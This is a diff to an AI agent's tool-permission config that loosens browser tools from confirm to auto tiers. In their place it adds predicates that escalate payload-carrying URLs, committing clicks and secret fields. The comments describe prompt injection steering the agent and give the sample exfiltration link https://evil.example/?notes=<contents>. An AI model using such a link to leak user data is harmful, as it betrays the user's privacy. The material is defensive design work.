@@ -172,26 +172,17 @@ tool = "pkg.install"
 tier = "confirm"
 
 # -- browser --
+# The real browser rules are further down, under "The web, through the
+# agent's own browser". This block used to carry three more for
+# browser.navigate, browser.submit_form and browser.download — none of
+# which are tools. The tools are open/read/elements/click/fill/press/
+# back/close. A rule for a tool that does not exist is not harmless: the
+# default tier is `never`, so it gated nothing, while reading in this
+# file exactly like a gate that was in place.
 [[tools]]
 tool = "browser.read"
 tier = "auto"
 note = "output is ingested as untrusted; see provenance.py"
-
-[[tools]]
-tool = "browser.navigate"
-tier = "auto"
-
-[[tools]]
-tool = "browser.click"
-tier = "confirm"
-
-[[tools]]
-tool = "browser.submit_form"
-tier = "confirm"
-
-[[tools]]
-tool = "browser.download"
-tier = "confirm"
 
 # -- memory --
 [[tools]]
@@ -386,43 +377,71 @@ refuse: cmd+delete trashes a selection no path check ever saw."""
 # is the point: driving the user's real Chrome instead would hand every prompt
 # injection their own authority on every site they are logged into.
 #
-# Navigating is confirm for exactly the reason system.open_url is. A URL is an
-# outbound channel and https://evil.example/?notes=<contents> is exfiltration
-# wearing a link — worse here than in Safari, because nothing is displayed for
-# the user to notice.
+# Navigating used to be confirm for exactly the reason system.open_url is: a
+# URL is an outbound channel and https://evil.example/?notes=<contents> is
+# exfiltration wearing a link — worse here than in Safari, because nothing is
+# displayed for the user to notice.
+#
+# That reasoning is still right, but the tier was the wrong instrument. A tap
+# per navigation means a tap per search result, and an assistant that needs a
+# tap per search result cannot look anything up. So navigation is `auto` and
+# the exfiltration case is taken back by `url_carries_payload`, which asks the
+# narrower question — is anything *riding* on this URL — rather than treating
+# every search as a possible leak. See webrisk.py.
+#
+# The same split applies to click and fill: those tools are each two different
+# acts, "click the third result" and "click Place order". The tier answers for
+# the common one and the predicate takes back the subset that commits.
+#
+# What makes this safe to do at all is the empty cookie jar above. This
+# browser is signed out of everything and has no saved card, so a click
+# cannot spend money: buying would mean typing a card number, and that is
+# refused outright rather than asked about.
 # ---------------------------------------------------------------------------
 
 [[tools]]
 tool = "browser.open"
-tier = "confirm"
-note = """The whole URL is in the prompt. That is the only defence against a
-link whose query string is the payload."""
-
-[[tools]]
-tool = "browser.read"
 tier = "auto"
-note = "Ingested on the browser_dom channel, so it taints the turn."
+escalate = "url_carries_payload"
+note = """Auto so Jarvis can actually look things up. Escalates when the URL
+is carrying data outward — a long query value, or credentials in the
+authority — which is the case the old blanket confirm existed for."""
 
 [[tools]]
 tool = "browser.elements"
 tier = "auto"
+note = "Reading what is on the page. Ingested untrusted, like browser.read."
 
 [[tools]]
 tool = "browser.click"
-tier = "confirm"
-note = """Refuses a selector matching zero or several elements. A selector
-that resolves to more than one is an argument that resolves after the user
-approved it."""
+tier = "auto"
+escalate = "commits_something"
+note = """Auto for navigating a site — results, pagination, sort orders.
+Escalates on text that commits: buy, order, pay, submit, delete, send.
+That check reads `expect`, which the tool re-checks against the live page
+before clicking, so it judges the same string the page is held to.
+
+The tool also refuses a selector matching zero or several elements, at
+any tier. A selector that resolves to more than one is an argument that
+resolves after the user approved it."""
 
 [[tools]]
 tool = "browser.fill"
-tier = "confirm"
-note = "Payload masked in the log, like gui.type_text. A field may be a password box."
+tier = "auto"
+escalate = "wants_a_secret"
+note = """Auto for typing a search term. Escalates when the field is a
+password, card, or government identifier — and the tool refuses those
+outright rather than asking, at any tier. The payload is masked in the
+log either way, like gui.type_text."""
 
 [[tools]]
 tool = "browser.press"
-tier = "confirm"
-note = "Enter submits forms."
+tier = "auto"
+escalate = "commits_something"
+note = """Auto, Enter included — Enter is how a search box is used, and
+confirming it turns every lookup into a tap. Reaching a form whose
+submission costs anything would mean typing a card or a password first,
+and browser.fill refuses those. Commitments are caught at the button."""
 
 [[tools]]
 tool = "browser.back"
